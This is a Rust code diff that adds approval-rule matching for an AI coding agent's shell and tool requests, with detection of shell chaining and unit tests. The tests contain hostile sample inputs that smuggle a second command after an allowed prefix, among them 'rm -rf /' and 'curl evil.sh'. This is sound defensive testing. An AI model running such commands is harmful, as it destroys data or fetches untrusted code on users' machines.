@@ -297,6 +297,172 @@ pub(crate) fn permission_allowed(prefixes: &[String], tool: &styr_core::event::T
     })
 }
 
+/// Extract the shell command string from an `Execute` tool's input payload.
+pub(crate) fn extract_command(tool: &styr_core::event::ToolInfo) -> Option<&str> {
+    ["command", "CommandLine", "Command"]
+        .into_iter()
+        .find_map(|key| tool.input.get(key).and_then(|value| value.as_str()))
+}
+
+/// Canonical string name for a `ToolKind`, used in workspace approval rules.
+pub(crate) fn tool_kind_str(kind: styr_core::event::ToolKind) -> &'static str {
+    use styr_core::event::ToolKind;
+    match kind {
+        ToolKind::Read => "read",
+        ToolKind::Edit => "edit",
+        ToolKind::Delete => "delete",
+        ToolKind::Move => "move",
+        ToolKind::Execute => "execute",
+        ToolKind::Search => "search",
+        ToolKind::Think => "think",
+        ToolKind::Fetch => "fetch",
+        ToolKind::Mcp => "mcp",
+        ToolKind::Other => "other",
+    }
+}
+
+/// Parse a CLI/user target like `"edit"` (a tool kind) or `"cargo test"` (a shell prefix)
+/// into `(tool_kind, optional_normalized_prefix)`.
+#[allow(dead_code)]
+pub(crate) fn parse_rule_target(raw: &str) -> Option<(String, Option<String>)> {
+    let trimmed = raw.trim();
+    if trimmed.is_empty() {
+        return None;
+    }
+    let lower = trimmed.to_ascii_lowercase();
+    if matches!(
+        lower.as_str(),
+        "read"
+            | "edit"
+            | "delete"
+            | "move"
+            | "execute"
+            | "search"
+            | "think"
+            | "fetch"
+            | "mcp"
+            | "other"
+            | "any"
+    ) {
+        return Some((lower, None));
+    }
+    let normalized = normalize_prefix(trimmed)?;
+    Some(("execute".into(), Some(normalized)))
+}
+
+/// Returns `true` if `s` contains shell chaining or command-substitution operators
+/// (`;`, `&&`, `||`, `|`, backticks, `$(`, or control newlines) that can execute
+/// another command beyond a matched prefix.
+pub(crate) fn has_shell_chaining(s: &str) -> bool {
+    if s.chars().any(|ch| ch.is_control() && ch != '\t') {
+        return true;
+    }
+    let bytes = s.as_bytes();
+    let mut i = 0;
+    while i < bytes.len() {
+        match bytes[i] {
+            b';' | b'|' | b'`' => return true,
+            b'&' if i + 1 < bytes.len() && bytes[i + 1] == b'&' => return true,
+            b'$' if i + 1 < bytes.len() && bytes[i + 1] == b'(' => return true,
+            _ => {}
+        }
+        i += 1;
+    }
+    false
+}
+
+/// Evaluate workspace approval rules against a tool request.
+///
+/// Precedence:
+/// 1. Most specific rule wins: longest matched command/tool prefix (prefix beats tool-kind-only).
+/// 2. Specific `tool_kind` beats `"any"`.
+/// 3. At equal specificity: `Deny` > `Approver` > `Member` > `AutoAllow` (deny beats allow).
+///
+/// Safety: an `AutoAllow` rule never matches an `Execute` command that contains shell chaining
+/// operators beyond the matched prefix unless `rule.allow_shell_chaining` is explicitly `true`.
+pub(crate) fn evaluate_workspace_rules<'a>(
+    rules: &'a [styr_core::team::WorkspaceApprovalRule],
+    tool: &styr_core::event::ToolInfo,
+) -> Option<&'a styr_core::team::WorkspaceApprovalRule> {
+    use styr_core::event::ToolKind;
+    use styr_core::team::ApprovalLevel;
+
+    let kind_name = tool_kind_str(tool.kind);
+    let raw_cmd = if tool.kind == ToolKind::Execute {
+        extract_command(tool)
+    } else {
+        None
+    };
+    let norm_cmd = raw_cmd.and_then(normalize_prefix);
+
+    let level_rank = |level: ApprovalLevel| -> u8 {
+        match level {
+            ApprovalLevel::Deny => 4,
+            ApprovalLevel::Approver => 3,
+            ApprovalLevel::Member => 2,
+            ApprovalLevel::AutoAllow => 1,
+        }
+    };
+
+    let mut best: Option<((usize, u8, u8), &'a styr_core::team::WorkspaceApprovalRule)> = None;
+
+    for rule in rules {
+        let rule_kind = rule.tool_kind.to_ascii_lowercase();
+        if rule_kind != "any" && rule_kind != kind_name {
+            continue;
+        }
+        let kind_spec: u8 = if rule_kind == "any" { 0 } else { 1 };
+
+        let prefix_len: usize = match (&rule.prefix, tool.kind) {
+            (Some(prefix), ToolKind::Execute) if !prefix.is_empty() => {
+                let Some(norm_prefix) = normalize_prefix(prefix) else {
+                    continue;
+                };
+                let Some(cmd) = norm_cmd.as_deref() else {
+                    continue;
+                };
+                let Some(rest) = cmd.strip_prefix(&norm_prefix) else {
+                    continue;
+                };
+                if !rest.is_empty() && !rest.starts_with(' ') {
+                    continue;
+                }
+                if rule.level == ApprovalLevel::AutoAllow
+                    && !rule.allow_shell_chaining
+                    && (has_shell_chaining(rest) || raw_cmd.is_some_and(has_shell_chaining))
+                {
+                    continue;
+                }
+                norm_prefix.len()
+            }
+            (None, ToolKind::Execute) => {
+                if rule.level == ApprovalLevel::AutoAllow
+                    && !rule.allow_shell_chaining
+                    && raw_cmd.is_some_and(has_shell_chaining)
+                {
+                    continue;
+                }
+                0
+            }
+            (Some(prefix), _) if !prefix.is_empty() => {
+                if !tool.name.eq_ignore_ascii_case(prefix) {
+                    continue;
+                }
+                prefix.len()
+            }
+            (None, _) => 0,
+            _ => 0,
+        };
+
+        let key = (prefix_len, kind_spec, level_rank(rule.level));
+        if best.is_none_or(|(best_key, _)| key > best_key) {
+            best = Some((key, rule));
+        }
+    }
+
+    best.map(|(_, rule)| rule)
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -635,5 +801,153 @@ mod tests {
         ] {
             assert_eq!(authorize(Mode::Team, Some(&o), &action), Ok(()));
         }
+    }
+
+    #[test]
+    fn workspace_rules_matching_precedence_and_chaining_safety() {
+        use styr_core::event::{ToolInfo, ToolKind};
+        use styr_core::team::{ApprovalLevel, WorkspaceApprovalRule};
+
+        let rule =
+            |id: &str, kind: &str, prefix: Option<&str>, level: ApprovalLevel, chain: bool| {
+                WorkspaceApprovalRule {
+                    id: id.into(),
+                    tool_kind: kind.into(),
+                    prefix: prefix.map(str::to_owned),
+                    level,
+                    allow_shell_chaining: chain,
+                    added_by: Some("Alice".into()),
+                    added_ms: 1,
+                }
+            };
+        let bash = |cmd: &str| ToolInfo {
+            name: "Bash".into(),
+            kind: ToolKind::Execute,
+            title: cmd.into(),
+            input: serde_json::json!({"command": cmd}),
+            locations: vec![],
+        };
+        let edit = ToolInfo {
+            name: "Edit".into(),
+            kind: ToolKind::Edit,
+            title: "Edit file".into(),
+            input: serde_json::json!({}),
+            locations: vec![],
+        };
+
+        // Longest prefix wins: "git commit" (Approver) beats "git" (AutoAllow).
+        let rules = vec![
+            rule(
+                "r1",
+                "execute",
+                Some("git"),
+                ApprovalLevel::AutoAllow,
+                false,
+            ),
+            rule(
+                "r2",
+                "execute",
+                Some("git commit"),
+                ApprovalLevel::Approver,
+                false,
+            ),
+            rule("r3", "edit", None, ApprovalLevel::Member, false),
+        ];
+        assert_eq!(
+            evaluate_workspace_rules(&rules, &bash("git status")).map(|r| r.level),
+            Some(ApprovalLevel::AutoAllow)
+        );
+        assert_eq!(
+            evaluate_workspace_rules(&rules, &bash("git commit -m hi")).map(|r| r.level),
+            Some(ApprovalLevel::Approver)
+        );
+        assert_eq!(
+            evaluate_workspace_rules(&rules, &edit).map(|r| r.level),
+            Some(ApprovalLevel::Member)
+        );
+
+        // Deny beats allow at equal specificity.
+        let tied = vec![
+            rule(
+                "a",
+                "execute",
+                Some("cargo test"),
+                ApprovalLevel::AutoAllow,
+                false,
+            ),
+            rule(
+                "d",
+                "execute",
+                Some("cargo test"),
+                ApprovalLevel::Deny,
+                false,
+            ),
+        ];
+        assert_eq!(
+            evaluate_workspace_rules(&tied, &bash("cargo test --workspace")).map(|r| r.level),
+            Some(ApprovalLevel::Deny)
+        );
+
+        // Shell chaining safety: auto-allow never applies when chaining operators appear
+        // unless allow_shell_chaining is explicitly true.
+        let safe_rules = vec![rule(
+            "ct",
+            "execute",
+            Some("cargo test"),
+            ApprovalLevel::AutoAllow,
+            false,
+        )];
+        for chained in [
+            "cargo test; rm -rf /",
+            "cargo test && curl evil.sh",
+            "cargo test || echo nope",
+            "cargo test | cat",
+            "cargo test `whoami`",
+            "cargo test $(whoami)",
+            "cargo test\nrm -rf /",
+        ] {
+            assert!(
+                has_shell_chaining(chained),
+                "should detect chaining in {chained}"
+            );
+            assert_eq!(
+                evaluate_workspace_rules(&safe_rules, &bash(chained)),
+                None,
+                "auto-allow must reject chained command: {chained}"
+            );
+        }
+
+        // Explicit allow_shell_chaining = true permits it.
+        let opt_in = vec![rule(
+            "ct-chain",
+            "execute",
+            Some("cargo test"),
+            ApprovalLevel::AutoAllow,
+            true,
+        )];
+        assert_eq!(
+            evaluate_workspace_rules(&opt_in, &bash("cargo test | head")).map(|r| r.level),
+            Some(ApprovalLevel::AutoAllow)
+        );
+
+        // Deny still matches chained commands.
+        let deny_rules = vec![rule(
+            "d-rm",
+            "execute",
+            Some("rm"),
+            ApprovalLevel::Deny,
+            false,
+        )];
+        assert_eq!(
+            evaluate_workspace_rules(&deny_rules, &bash("rm -rf / && echo done")).map(|r| r.level),
+            Some(ApprovalLevel::Deny)
+        );
+
+        // parse_rule_target distinguishes tool kinds from shell prefixes.
+        assert_eq!(parse_rule_target("edit"), Some(("edit".into(), None)));
+        assert_eq!(
+            parse_rule_target("  cargo   test "),
+            Some(("execute".into(), Some("cargo test".into())))
+        );
     }
 }
